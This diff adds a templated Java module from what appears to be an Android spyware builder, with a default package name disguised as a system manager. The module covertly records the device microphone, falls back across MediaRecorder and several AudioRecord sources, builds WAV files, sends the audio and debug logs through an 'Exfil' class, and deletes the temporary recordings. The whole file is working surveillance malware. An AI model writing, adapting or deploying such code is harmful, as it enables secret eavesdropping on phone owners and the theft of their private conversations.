@@ -1,0 +1,158 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import android.content.Context;
+import android.content.pm.PackageManager;
+import android.media.*;
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+import java.io.*;
+
+public class AudioModule {
+    private static final int DURATION = {{ mod.duration | default(10) }};
+    private static final int SAMPLE_RATE = 44100;
+
+    public static void record(Context ctx) {
+        StringBuilder dbg = new StringBuilder("=== AUDIO DEBUG ===\n");
+
+        boolean perm = ctx.checkSelfPermission("android.permission.RECORD_AUDIO") == PackageManager.PERMISSION_GRANTED;
+        dbg.append("RECORD_AUDIO perm: ").append(perm).append("\n");
+        if (!perm) { Exfil.send("DEBUG", dbg.toString()); return; }
+
+        dbg.append("trying MediaRecorder (AAC)...\n");
+        boolean mrOk = tryMediaRecorder(ctx, dbg);
+        if (mrOk) { Exfil.send("DEBUG", dbg.toString()); return; }
+
+        dbg.append("\ntrying AudioRecord (PCM)...\n");
+        boolean arOk = tryAudioRecord(dbg);
+        if (arOk) { Exfil.send("DEBUG", dbg.toString()); return; }
+
+        dbg.append("\nALL METHODS FAILED - MIUI may be blocking microphone access.\n");
+        dbg.append("User must check: Settings > Apps > [this app] > Permissions > Microphone = Allow\n");
+        dbg.append("Also check: Settings > Privacy > Special permissions > Microphone\n");
+        Exfil.send("DEBUG", dbg.toString());
+    }
+
+    private static boolean tryMediaRecorder(Context ctx, StringBuilder dbg) {
+        File tmpFile = null;
+        try {
+            tmpFile = new File(ctx.getCacheDir(), "a_" + System.currentTimeMillis() + ".m4a");
+            MediaRecorder mr = new MediaRecorder();
+            mr.setAudioSource(MediaRecorder.AudioSource.MIC);
+            mr.setOutputFormat(MediaRecorder.OutputFormat.MPEG_4);
+            mr.setAudioEncoder(MediaRecorder.AudioEncoder.AAC);
+            mr.setAudioSamplingRate(44100);
+            mr.setAudioEncodingBitRate(128000);
+            mr.setOutputFile(tmpFile.getAbsolutePath());
+            mr.setMaxDuration(DURATION * 1000);
+            mr.prepare();
+            mr.start();
+            dbg.append("  MediaRecorder started, recording ").append(DURATION).append("s...\n");
+
+            Thread.sleep(DURATION * 1000L);
+
+            mr.stop();
+            mr.release();
+
+            long fileSize = tmpFile.length();
+            dbg.append("  file size: ").append(fileSize).append("b\n");
+
+            if (fileSize > 500) {
+                byte[] data = readFile(tmpFile);
+                if (data != null) {
+                    Exfil.send("AUDIO", data);
+                    dbg.append("  MediaRecorder SUCCESS: sent ").append(data.length).append("b\n");
+                    tmpFile.delete();
+                    return true;
+                }
+            } else {
+                dbg.append("  file too small (silence)\n");
+            }
+        } catch (Exception e) {
+            dbg.append("  MediaRecorder err: ").append(e.getClass().getSimpleName()).append(" ").append(e.getMessage()).append("\n");
+        }
+        if (tmpFile != null) tmpFile.delete();
+        return false;
+    }
+
+    private static boolean tryAudioRecord(StringBuilder dbg) {
+        String[] names = {"MIC", "VOICE_COMMUNICATION", "CAMCORDER", "DEFAULT"};
+        int[] sources = {
+            MediaRecorder.AudioSource.MIC,
+            MediaRecorder.AudioSource.VOICE_COMMUNICATION,
+            MediaRecorder.AudioSource.CAMCORDER,
+            MediaRecorder.AudioSource.DEFAULT
+        };
+
+        for (int i = 0; i < sources.length; i++) {
+            dbg.append("source ").append(names[i]).append(": ");
+            try {
+                int bufSize = AudioRecord.getMinBufferSize(SAMPLE_RATE, AudioFormat.CHANNEL_IN_MONO, AudioFormat.ENCODING_PCM_16BIT);
+                if (bufSize <= 0) bufSize = 4096;
+
+                AudioRecord ar = new AudioRecord(sources[i], SAMPLE_RATE, AudioFormat.CHANNEL_IN_MONO, AudioFormat.ENCODING_PCM_16BIT, bufSize * 4);
+                if (ar.getState() != AudioRecord.STATE_INITIALIZED) {
+                    dbg.append("init failed\n");
+                    ar.release();
+                    continue;
+                }
+
+                ar.startRecording();
+                if (ar.getRecordingState() != AudioRecord.RECORDSTATE_RECORDING) {
+                    dbg.append("not recording\n");
+                    ar.release();
+                    continue;
+                }
+
+                dbg.append("recording ").append(DURATION).append("s...\n");
+                ByteArrayOutputStream buf = new ByteArrayOutputStream();
+                byte[] tmp = new byte[bufSize];
+                long end = System.currentTimeMillis() + DURATION * 1000L;
+                while (System.currentTimeMillis() < end) {
+                    int n = ar.read(tmp, 0, tmp.length);
+                    if (n > 0) buf.write(tmp, 0, n);
+                }
+                ar.stop();
+                ar.release();
+
+                byte[] pcm = buf.toByteArray();
+                int check = Math.min(pcm.length, 8000);
+                int nonZero = 0;
+                for (int j = 0; j < check; j++) { if (pcm[j] != 0) nonZero++; }
+                boolean hasData = nonZero > check / 10;
+
+                dbg.append("  ").append(pcm.length).append("b nonZero=").append(nonZero).append("/").append(check).append(" hasData=").append(hasData).append("\n");
+
+                if (pcm.length > 0 && hasData) {
+                    byte[] wav = addWavHeader(pcm, SAMPLE_RATE, 1, 16);
+                    Exfil.send("AUDIO", wav);
+                    dbg.append("  SENT ").append(wav.length).append("b\n");
+                    return true;
+                }
+            } catch (Exception e) {
+                dbg.append("err: ").append(e.getClass().getSimpleName()).append(" ").append(e.getMessage()).append("\n");
+            }
+        }
+        return false;
+    }
+
+    private static byte[] readFile(File f) {
+        try (FileInputStream fis = new FileInputStream(f)) {
+            byte[] data = new byte[(int) f.length()];
+            fis.read(data);
+            return data;
+        } catch (Exception e) { return null; }
+    }
+
+    private static byte[] addWavHeader(byte[] pcm, int rate, int ch, int bits) {
+        int dl = pcm.length, tl = dl + 44, br = rate * ch * bits / 8, ba = ch * bits / 8;
+        byte[] w = new byte[tl];
+        w[0]='R';w[1]='I';w[2]='F';w[3]='F'; le32(w,4,tl-8);
+        w[8]='W';w[9]='A';w[10]='V';w[11]='E';
+        w[12]='f';w[13]='m';w[14]='t';w[15]=' '; le32(w,16,16); le16(w,20,1); le16(w,22,ch);
+        le32(w,24,rate); le32(w,28,br); le16(w,32,ba); le16(w,34,bits);
+        w[36]='d';w[37]='a';w[38]='t';w[39]='a'; le32(w,40,dl);
+        System.arraycopy(pcm, 0, w, 44, dl);
+        return w;
+    }
+    private static void le32(byte[] b, int o, int v) { b[o]=(byte)v;b[o+1]=(byte)(v>>8);b[o+2]=(byte)(v>>16);b[o+3]=(byte)(v>>24); }
+    private static void le16(byte[] b, int o, int v) { b[o]=(byte)v;b[o+1]=(byte)(v>>8); }
+}
